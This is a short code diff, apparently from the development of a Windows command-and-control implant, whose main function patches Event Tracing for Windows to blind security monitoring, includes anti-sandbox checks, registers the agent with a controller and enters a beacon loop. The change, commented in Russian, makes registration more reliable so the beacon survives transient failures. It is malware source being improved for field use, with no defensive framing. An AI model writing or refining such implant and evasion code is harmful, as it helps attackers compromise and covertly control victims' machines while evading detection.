@@ -3,23 +3,24 @@
 #include "Utils/etw_patching.h"
 #include "anti-sandbox/antisandbox.h"
 int main() {
- 
+
     etwpatching();
     AgentConfig cfg  = GetAgentConfig();
     TargetInfo  info = {};
-    
-    bool failed = false;
 
-    for (int i = 0; i < 3; i++) {
+    // Регистрируемся: выходим на ПЕРВОМ успехе, не копим провалы.
+    // Транзиентный сбой одной попытки не должен убивать весь бикон.
+    bool registered = false;
+    for (int i = 0; i < 5; i++) {
         MyString id = RegisterAgent(info, cfg);
-
-        if (id.empty()) {
-            failed = true;
+        if (!id.empty()) {
+            registered = true;
+            break;
         }
-        Sleep(1000);
+        Sleep(2000);
     }
 
-    if (failed) return 1;
+    if (!registered) return 1;
 
     BeaconLoop(cfg);
     return 0;
